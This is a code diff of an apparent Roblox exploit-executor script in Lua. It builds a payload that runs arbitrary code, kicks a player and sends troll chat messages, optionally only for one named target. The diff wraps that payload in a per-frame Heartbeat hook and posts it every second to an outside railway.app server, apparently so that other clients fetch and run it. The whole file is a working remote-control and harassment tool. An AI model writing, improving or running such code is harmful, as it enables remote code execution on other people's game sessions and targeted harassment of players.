@@ -82,6 +82,8 @@ tab:CreateInput({
 })
 
 -- thing
+local RunService = game:GetService("RunService")
+
 local function serialize(v)
     local t = type(v)
     if t == "string" then return string.format("%q", v)
@@ -99,12 +101,12 @@ local function serialize(v)
 end
 
 local assigns = string.format([=[
-getgenv().RUNCCODE = %s
-getgenv().CCODE = %s
-getgenv().KICKTHEPLAYER = %s
-getgenv().TROLLMESSAGE = %s
-getgenv().MESSAGETEXTMESSAGESEND = %s
-getgenv().SENDMESSAGES = %s
+    getgenv().RUNCCODE = %s
+    getgenv().CCODE = %s
+    getgenv().KICKTHEPLAYER = %s
+    getgenv().TROLLMESSAGE = %s
+    getgenv().MESSAGETEXTMESSAGESEND = %s
+    getgenv().SENDMESSAGES = %s
 ]=],
     serialize(getgenv().RunCodeOn),
     serialize(getgenv().RunCodeCode),
@@ -114,23 +116,36 @@ getgenv().SENDMESSAGES = %s
     serialize(getgenv().SendMessage)
 )
 
-local payload
+-- Build the inner code that runs every heartbeat
+local inner
 if UseTarget == true then
-    payload = string.format([=[
-if game.Players.LocalPlayer.Name == %s then
+    inner = string.format([=[
+    if game.Players.LocalPlayer.Name == %s then
 %s
-end
+    end
 ]=], serialize(getgenv().target), assigns)
 else
-    payload = assigns
+    inner = assigns
 end
--- post
-while active == true do
-http_request({
-    Url = "https://dddddskwkswmwmsks.up.railway.app/",
-    Method = "POST",
-    Headers = { ["Content-Type"] = "text/plain" },
-    Body = payload,
-})
-task.wait(0.1)
+
+-- Wrap it in a Heartbeat connection
+local payload = string.format([=[
+local RunService = game:GetService("RunService")
+if getgenv()._hbConn then getgenv()._hbConn:Disconnect() end
+getgenv()._hbConn = RunService.Heartbeat:Connect(function()
+%s
+end)
+]=], inner)
+
+-- Send every second
+while true do
+    pcall(function()
+        http_request({
+            Url = "https://dddddskwkswmwmsks.up.railway.app/",
+            Method = "POST",
+            Headers = { ["Content-Type"] = "text/plain" },
+            Body = payload,
+        })
+    end)
+    task.wait(1)
 end
